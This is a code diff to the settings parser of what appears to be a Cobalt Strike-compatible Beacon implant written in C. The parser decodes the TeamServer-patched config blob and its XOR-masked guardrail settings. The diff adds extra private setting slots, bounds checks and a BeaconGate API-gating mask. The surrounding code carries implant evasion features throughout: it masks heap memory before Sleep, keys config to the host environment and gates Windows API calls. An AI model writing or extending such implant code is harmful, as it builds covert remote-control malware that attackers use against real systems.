@@ -6,6 +6,7 @@
 #include <string.h>
 #include "parse.h"
 #include "beacon.h"
+#include "beacon_gate.h" /* GATE_API_COUNT: how many bytes setting 78 has */
 #include "track_memory.h"
 #include "datastore.h"
 #include "lit.h"     /* XLIT_MUL / XLIT_ADD: the step of the config block's key stream */
@@ -30,25 +31,43 @@ setting * settings;
 setting * guard_settings;
 void    * beacon_ptr;
 
+/* Slots of the settings table: one per official index (0..127), then one
+ * per index of ours (SETTING_PRIVATE_BASE and up - the official table goes
+ * on from 91, so ours sit well above it). slot_of maps an index to its slot;
+ * -1 for an index that is neither. */
+#define SETTINGS_SLOTS        128
+#define SETTING_PRIVATE_COUNT 16
+#define SETTINGS_TOTAL        (SETTINGS_SLOTS + SETTING_PRIVATE_COUNT)
+
+static int slot_of(int field) {
+	if (field >= 0 && field < SETTINGS_SLOTS)
+		return field;
+	if (field >= SETTING_PRIVATE_BASE && field < SETTING_PRIVATE_BASE + SETTING_PRIVATE_COUNT)
+		return SETTINGS_SLOTS + (field - SETTING_PRIVATE_BASE);
+	return -1;
+}
+
 /* byte length of each TYPE_PTR setting's malloc'd blob (0 = not a ptr
  * setting). Consumers walking a setting's TLVs need the real allocation
  * size - guessing a constant over-reads the heap when the setting is
- * shorter (see hostprof_reload). */
-static unsigned int setting_lengths[128];
+ * shorter (see hostprof_reload). Indexed by slot. */
+static unsigned int setting_lengths[SETTINGS_TOTAL];
 
 /* C-58: live settings-table write (beacon_gate runtime toggle - same
  * in-place semantics as the beacon_config host hot-swap). */
 void setting_apply_int(int field, int value) {
-	if (field < 0 || field >= 128)
+	int slot = slot_of(field);
+	if (slot < 0)
 		return;
-	settings[field].type = TYPE_INT;
-	settings[field].value.i_value = value;
+	settings[slot].type = TYPE_INT;
+	settings[slot].value.i_value = value;
 }
 
 unsigned int setting_length(int field) {
-	if (field < 0 || field >= 128)
+	int slot = slot_of(field);
+	if (slot < 0)
 		return 0;
-	return setting_lengths[field];
+	return setting_lengths[slot];
 }
 
 /* 4.9.1 TeamServer writes exactly Settings.PATCH_SIZE bytes at AAAABBBB
@@ -115,7 +134,11 @@ void settings_set_env_override(const char * user, const char * computer, const c
 }
 
 setting setting_get(int id) {
-	return settings[id];
+	static const setting none = { TYPE_NONE, { 0 } };
+	int slot = slot_of(id);
+	if (slot < 0)
+		return none;
+	return settings[slot];
 }
 
 /* PATCH_SIZE = sizeof(arguments) */
@@ -243,6 +266,28 @@ char * setting_ptr(int field) {
 
 unsigned int setting_len(int field) {
 	return strlen(setting_ptr(field));
+}
+
+/* setting 78 (stage.beacon_gate): one byte per API the profile gates, 0 or
+ * 1, in the order of the sleepmask kit's WinApi enum - which is the order
+ * of GATE_API_* (beacon_gate.h). As the bitmask gate_api_enabled tests. A
+ * missing blob gates nothing; one longer than the API list is read up to
+ * its end. */
+unsigned int setting_gate_mask(void) {
+	unsigned char * options = (unsigned char *)setting_ptr(SETTING_BEACON_GATE);
+	unsigned int length = setting_length(SETTING_BEACON_GATE);
+	unsigned int mask = 0;
+	unsigned int i;
+
+	if (options == NULL)
+		return 0;
+	if (length > GATE_API_COUNT)
+		length = GATE_API_COUNT;
+	for (i = 0; i < length; i++) {
+		if (options[i] != 0)
+			mask |= 1u << i;
+	}
+	return mask;
 }
 
 /* BeaconGuardrails.mask_forwards: data[i] ^= key[i % keylen] */
@@ -389,6 +434,7 @@ static void parse_tlv_table(setting * table, int ntable, char * blob, int bloble
 	short index;
 	short type;
 	short length;
+	int slot;
 	char * ptr;
 
 	data_init(&parser, blob, bloblen);
@@ -398,30 +444,31 @@ static void parse_tlv_table(setting * table, int ntable, char * blob, int bloble
 			break;
 		type = data_short(&parser);
 		length = data_short(&parser);
-		if (index >= ntable) {
+		slot = slot_of(index);
+		if (slot < 0 || slot >= ntable) {
 			data_ptr(&parser, length);
 			continue;
 		}
-		table[index].type = type;
+		table[slot].type = type;
 		switch (type) {
 		case TYPE_SHORT:
-			table[index].value.s_value = data_short(&parser);
+			table[slot].value.s_value = data_short(&parser);
 			break;
 		case TYPE_INT:
-			table[index].value.i_value = data_int(&parser);
+			table[slot].value.i_value = data_int(&parser);
 			break;
 		case TYPE_PTR:
 			ptr = data_ptr(&parser, length);
 			if (ptr == NULL)
 				break;
-			table[index].value.p_value = (char *)malloc(length);
-			if (table[index].value.p_value == NULL)
+			table[slot].value.p_value = (char *)malloc(length);
+			if (table[slot].value.p_value == NULL)
 				break;
-			setting_lengths[index] = length;
-			memcpy(table[index].value.p_value, ptr, length);
+			setting_lengths[slot] = length;
+			memcpy(table[slot].value.p_value, ptr, length);
 			/* Gargle sections table is walked during XOR; masking it in
 			 * heap_records encrypts the walk list before Sleep. */
-			track_memory_add(table[index].value.p_value, length, TRACK_MEMORY_MALLOC,
+			track_memory_add(table[slot].value.p_value, length, TRACK_MEMORY_MALLOC,
 				index == SETTING_GARGLE_SECTIONS ? FALSE : TRUE, NULL);
 			break;
 		default:
@@ -441,14 +488,14 @@ void settings_init(void * bptr) {
 
 	beacon_ptr = bptr;
 
-	settings = (setting *)malloc(sizeof(setting) * 128);
-	memset(settings, 0, sizeof(setting) * 128);
-	track_memory_add(settings, sizeof(setting) * 128, TRACK_MEMORY_MALLOC, TRUE, NULL);
+	settings = (setting *)malloc(sizeof(setting) * SETTINGS_TOTAL);
+	memset(settings, 0, sizeof(setting) * SETTINGS_TOTAL);
+	track_memory_add(settings, sizeof(setting) * SETTINGS_TOTAL, TRACK_MEMORY_MALLOC, TRUE, NULL);
 	memset(setting_lengths, 0, sizeof(setting_lengths));
 
-	guard_settings = (setting *)malloc(sizeof(setting) * 128);
-	memset(guard_settings, 0, sizeof(setting) * 128);
-	track_memory_add(guard_settings, sizeof(setting) * 128, TRACK_MEMORY_MALLOC, TRUE, NULL);
+	guard_settings = (setting *)malloc(sizeof(setting) * SETTINGS_TOTAL);
+	memset(guard_settings, 0, sizeof(setting) * SETTINGS_TOTAL);
+	track_memory_add(guard_settings, sizeof(setting) * SETTINGS_TOTAL, TRACK_MEMORY_MALLOC, TRUE, NULL);
 
 	memset(user, 0, sizeof(user));
 	memset(computer, 0, sizeof(computer));
@@ -488,7 +535,7 @@ void settings_init(void * bptr) {
 			unsigned char k8a = 0x8A;
 			xor_forwards(guard_work, GUARD_BLOB_SIZE, &k8a, 1);
 		}
-		parse_tlv_table(guard_settings, 128, (char *)guard_work, GUARD_BLOB_SIZE);
+		parse_tlv_table(guard_settings, SETTINGS_TOTAL, (char *)guard_work, GUARD_BLOB_SIZE);
 		memset(guard_work, 0, sizeof(guard_work));
 
 	/* Reverse of BeaconPayload hashWithUsername/Computer/Domain/LocalIP
@@ -512,7 +559,7 @@ void settings_init(void * bptr) {
 		}
 	}
 
-	parse_tlv_table(settings, 128, myargs, SETTINGS_BLOB_SIZE);
+	parse_tlv_table(settings, SETTINGS_TOTAL, myargs, SETTINGS_BLOB_SIZE);
 	memset(myargs, 0, PATCH_SIZE);
 	cs49_apply_settings();
 }
